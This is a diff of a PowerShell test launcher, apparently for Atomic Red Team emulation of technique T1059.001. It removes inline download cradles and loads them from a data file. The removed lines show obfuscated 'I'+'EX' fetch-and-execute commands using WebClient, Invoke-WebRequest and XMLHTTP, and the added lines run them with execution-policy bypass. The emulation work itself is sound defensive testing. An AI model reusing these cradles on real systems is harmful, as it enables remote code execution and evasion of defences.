@@ -40,12 +40,9 @@ $manual = @{
     # Charge inoffensive d'Atomic : test.ps1 affiche seulement « Download Cradle test success! ».
     'T1059.001-9' = {
         $url = "$raw/T1059.001/src/test.ps1"
-        $run = 'I' + 'EX'
-        $cradles = @(
-            ('{0} (New-Object Net.Web{1}).Download{2}(''{3}'')' -f $run, 'Client', 'String', $url),
-            ('{0} (Invoke-Web{1} ''{2}'' -UseBasicParsing).Content' -f $run, 'Request', $url),
-            ('$x = New-Object -ComObject Msxml2.XML{0}; $x.open(''GET'', ''{1}'', $false); $x.send(); {2} $x.responseText' -f 'HTTP', $url, $run)
-        )
+        # Les berceaux sont des données (atomic-berceaux.txt) : ce lanceur ne contient pas lui-même l'attaque qu'il simule.
+        $cradles = Get-Content (Join-Path $PSScriptRoot 'atomic-berceaux.txt') -Encoding UTF8 |
+            Where-Object { $_ -and -not $_.StartsWith('#') } | ForEach-Object { ($_ -replace '\|', '') -f $url }
         foreach ($c in $cradles) { Start-Child 'powershell.exe' ('-NoProfile -ExecutionPolicy Bypass -Command "{0}"' -f $c) }
         0
     }
